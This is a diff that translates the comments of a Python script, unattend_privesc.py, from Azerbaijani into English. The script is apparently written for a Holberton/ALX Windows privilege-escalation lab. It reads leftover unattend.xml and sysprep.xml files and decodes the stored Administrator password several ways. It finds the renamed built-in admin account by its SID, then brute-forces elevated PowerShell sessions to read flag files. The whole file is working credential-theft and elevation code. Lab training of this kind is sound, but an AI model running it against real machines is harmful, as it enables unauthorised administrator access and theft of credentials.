@@ -2,35 +2,39 @@
 """
 unattend_privesc.py  (v2 - robust decode + auto username detection)
 =====================================================================
-Windows Privilege Escalation vasitesile Unattended Installation Files.
+Windows privilege escalation via unattended installation files.
 
-DEYISIKLIKLER (v1 -> v2), real LAB01 testinde tapilan problemlere gore:
+When Windows is deployed automatically, the answer file (unattend.xml /
+sysprep.xml) often keeps the local Administrator password, either in clear
+text or as a weakly "encoded" Base64 string. If such a file is left on disk,
+any low-privileged user who can read it may recover the Administrator
+credentials and elevate.
 
-  - v1: <PlainText>true</PlainText> gorende hec decode etmirdi -> lab
-    faylinda bu bayraq YANLIS/aldadici oldugu ucun sifre hec vaxt duzgun
-    cixarilmirdi (xam base64 setri sifre kimi qebul edilirdi).
-    v2: PlainText bayragina "kor-koranə" etibar etmir, BIR NECE decode
-    strategiyasini paralel sinayir (UTF-16LE+suffix VE sade tek-qat
-    base64) ve netice icindeki "temiz" (cap oluna bilen) namizedleri
-    prioritetlesdirir.
+CHANGES (v1 -> v2), based on problems found while testing against the real
+LAB01 machine:
 
-  - v1: hedef useri hemise "Administrator" hesab edirdi.
-    v2: Get-LocalUser ile SID-i "-500" ile biten (yeni built-in
-    Administrator hesabi, adi ne olursa olsun) hesabi avtomatik askar
-    edir; tapa bilmese "SuperAdministrator" ve "Administrator"-u ehtiyat
-    namized kimi sinayir.
+  - v1 did not decode anything when it saw <PlainText>true</PlainText>, so on
+    a lab file where that flag was wrong/misleading the raw Base64 string was
+    treated as the password and authentication always failed.
+    v2 does NOT blindly trust the PlainText flag: it tries several decode
+    strategies in parallel and prioritises the "clean" (printable) candidates.
 
-  - v2: her (username, password) kombinasiyasini novbe ile sinayir,
-    ugurlu olanda dayanir; Desktop yolunu "C:\\Users\\*\\Desktop"
-    wildcard ile axtarir (profil qovlugunun deqiq adindan asili olmadan).
+  - v1 always assumed the target user was literally "Administrator".
+    v2 auto-detects the built-in Administrator account by its SID ending in
+    "-500" (whatever it was renamed to) via Get-LocalUser, and falls back to
+    "SuperAdministrator" and "Administrator" as backup candidates.
 
-ISTIFADE:
+  - v2 tries each (username, password) combination in turn and stops on the
+    first success. It searches the Desktop with the wildcard
+    "C:\\Users\\*\\Desktop" so it does not depend on the exact profile name.
+
+USAGE:
     python unattend_privesc.py
 
-QEYD: Bu skript YALNIZ icazeli, tehsil meqsedli laboratoriya muhitlerinde
-      (Holberton/ALX Windows Privilege Escalation modulu, LAB01 VM) istifade
-      ucundur. Sifre hec bir yerde hardcode edilmir - butunlukle runtime-da
-      hedef sistemin ozunden cixarilir.
+NOTE: This script is intended ONLY for authorised, educational lab
+      environments (the Holberton/ALX Windows Privilege Escalation module,
+      LAB01 VM). No password is hardcoded anywhere - every credential is
+      recovered at runtime from the target system itself.
 """
 
 import os
@@ -65,17 +69,17 @@ PLAINTEXT_RE = re.compile(r"<PlainText>(.*?)</PlainText>", re.IGNORECASE | re.DO
 
 
 def find_unattend_files():
-    """Standart yollarda movcud olan unattend/sysprep fayllarini qaytarir."""
+    """Return the unattend/sysprep files that exist in the standard paths."""
     return [p for p in UNATTEND_CANDIDATE_PATHS if os.path.isfile(p)]
 
 
 def extract_admin_password_field(filepath):
-    """<AdministratorPassword> blokundan <Value> ve <PlainText> cixarir."""
+    """Extract <Value> and <PlainText> from the <AdministratorPassword> block."""
     try:
         with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
             content = f.read()
     except (PermissionError, FileNotFoundError) as e:
-        print(f"[!] {filepath} oxuna bilmedi: {e}")
+        print(f"[!] Could not read {filepath}: {e}")
         return None, None
 
     block_match = ADMIN_BLOCK_RE.search(content)
@@ -95,20 +99,19 @@ def extract_admin_password_field(filepath):
 
 
 # ---------------------------------------------------------------------------
-# 3. DECODING  (v2: coxlu strategiya, PlainText bayragina kor-koranə guvenmir)
+# 3. DECODING  (v2: multiple strategies, does not blindly trust PlainText)
 # ---------------------------------------------------------------------------
 def decode_unattend_password(value, is_plaintext, suffix="AdministratorPassword"):
     """
-    Sifreni bir nece mumkun strategiya ile desifre etmeye calisir ve
-    temiz (cap oluna bilen) namizedlerin siyahisini qaytarir, en cox
-    ehtimal olunandan basliyaraq. Duplikatlari silir.
+    Try to decode the password with several possible strategies and return a
+    list of clean (printable) candidates, most likely first, de-duplicated.
 
-    Strategiya A: XML "PlainText=true" deyir -> deyer artiq aciq metndir.
-    Strategiya B: Microsoft-un resmi qaydasi -> Base64(UTF16LE(sifre+suffix)).
-    Strategiya C: Bezi CTF/lab muhitleri MS qaydasini izlemir, sadece
-                  sifreni birbasa tek-qat Base64(ASCII/UTF-8)-e cevirir
-                  (hec UTF-16LE, hec suffix olmadan) - bizim LAB01
-                  numunemizde MEHZ bu hal bas verdi.
+    Strategy A: XML says "PlainText=true" -> the value is already clear text.
+    Strategy B: Microsoft's official rule -> Base64(UTF16LE(password + suffix)).
+    Strategy C: some CTF/lab environments do not follow the MS rule and simply
+                Base64-encode the password directly (single pass, ASCII/UTF-8,
+                no UTF-16LE and no suffix) - which is exactly what happened in
+                our LAB01 sample.
     """
     if value is None:
         return []
@@ -145,13 +148,13 @@ def decode_unattend_password(value, is_plaintext, suffix="AdministratorPassword"
 
 
 # ---------------------------------------------------------------------------
-# 3b. BUILT-IN ADMIN HESABININ ADINI AVTOMATIK ASKAR ETME
+# 3b. AUTO-DETECT THE BUILT-IN ADMIN ACCOUNT NAME
 # ---------------------------------------------------------------------------
 def find_builtin_admin_username():
     """
-    Yerli built-in Administrator hesabini (SID-i '...-500' ile bitir)
-    tapmaga calisir - hesab 'SuperAdministrator' kimi yeniden adlandirilmis
-    olsa bele duzgun useri avtomatik askar edir.
+    Try to find the local built-in Administrator account (SID ending in
+    '-500'), so the correct user is detected automatically even if the
+    account has been renamed to something like 'SuperAdministrator'.
     """
     try:
         result = subprocess.run(
@@ -164,20 +167,20 @@ def find_builtin_admin_username():
         name = result.stdout.strip()
         return name if name else None
     except Exception as e:
-        print(f"[!] Yerli admin hesabi avtomatik askar edile bilmedi: {e}")
+        print(f"[!] Could not auto-detect the local admin account: {e}")
         return None
 
 
 # ---------------------------------------------------------------------------
-# 4. ADMIN SESSION (PSCredential ile elevation)
+# 4. ADMIN SESSION (elevation via PSCredential)
 # ---------------------------------------------------------------------------
 def spawn_admin_session_and_read_flag(username, password):
     """
-    Verilen (username, password) cutu ile elevated PowerShell sessiyasi
-    acmaga calisir. Ugurlu olarsa, butun C:\\Users\\*\\Desktop qovluqlarinda
-    '*flag*' fayllarini axtarib mezmununu cap edir ve True qaytarir.
-    Ugursuz olarsa (yanlis credential) sakit sekilde False qaytarir ki,
-    novbeti namized sinana bilsin.
+    Try to open an elevated PowerShell session with the given (username,
+    password) pair. On success, look for '*flag*' files in every
+    C:\\Users\\*\\Desktop folder, print their contents and return True.
+    On failure (wrong credentials) return False quietly so the next
+    candidate can be tried.
     """
     tmp_out = os.path.join(tempfile.gettempdir(), "unattend_flag_out.txt")
     if os.path.exists(tmp_out):
@@ -204,18 +207,18 @@ def spawn_admin_session_and_read_flag(username, password):
     )
 
     if "ELEVATION_FAILED" in result.stdout or "ELEVATION_FAILED" in (result.stderr or ""):
-        print(f"    [-] {username} / {password!r} -> credential-lar redd edildi.")
+        print(f"    [-] {username} / {password!r} -> credentials rejected.")
         return False
 
     if os.path.exists(tmp_out):
         with open(tmp_out, "r", encoding="utf-8", errors="ignore") as f:
             flag_content = f.read().strip()
         if flag_content:
-            print(f"\n[+] UGUR!  Username: {username}   Password: {password}")
+            print(f"\n[+] SUCCESS!  Username: {username}   Password: {password}")
             print(f"[+] FLAG:\n{flag_content}\n")
             return True
 
-    print(f"    [-] {username} / {password!r} -> elevated sessiya acildi, amma flag tapilmadi.")
+    print(f"    [-] {username} / {password!r} -> elevated session opened, but no flag found.")
     return False
 
 
@@ -223,27 +226,27 @@ def spawn_admin_session_and_read_flag(username, password):
 # MAIN
 # ---------------------------------------------------------------------------
 def main():
-    print("[*] Unattended installation faylları axtarılır...\n")
+    print("[*] Searching for unattended installation files...\n")
     files = find_unattend_files()
 
     if not files:
-        print("[-] Standart yollarda hec bir unattend/sysprep fayli tapilmadi.")
+        print("[-] No unattend/sysprep file found in the standard paths.")
         sys.exit(1)
 
     for filepath in files:
-        print(f"[+] Tapildi: {filepath}")
+        print(f"[+] Found: {filepath}")
         value, is_plaintext = extract_admin_password_field(filepath)
 
         if value is None:
-            print("    [-] Bu faylda <AdministratorPassword> sahesi tapilmadi.\n")
+            print("    [-] No <AdministratorPassword> field in this file.\n")
             continue
 
         password_candidates = decode_unattend_password(value, is_plaintext)
         if not password_candidates:
-            print("    [-] Sifre desifre edile bilmedi.\n")
+            print("    [-] Could not decode the password.\n")
             continue
 
-        print(f"    [+] Mumkun sifre namizedleri: {password_candidates}")
+        print(f"    [+] Possible password candidates: {password_candidates}")
 
         detected_user = find_builtin_admin_username()
         username_candidates = []
@@ -251,16 +254,16 @@ def main():
             if u and u not in username_candidates:
                 username_candidates.append(u)
 
-        print(f"    [+] Yoxlanacaq istifadeci adlari: {username_candidates}\n")
+        print(f"    [+] Usernames to try: {username_candidates}\n")
 
         for username in username_candidates:
             for password in password_candidates:
-                print(f"[*] Cehd olunur: {username} / {password}")
+                print(f"[*] Trying: {username} / {password}")
                 if spawn_admin_session_and_read_flag(username, password):
                     return
         print()
 
-    print("[-] Hec bir (username, password) kombinasiyasi ile elevated sessiya acila bilmedi.")
+    print("[-] Could not open an elevated session with any (username, password) combination.")
 
 
 if __name__ == "__main__":
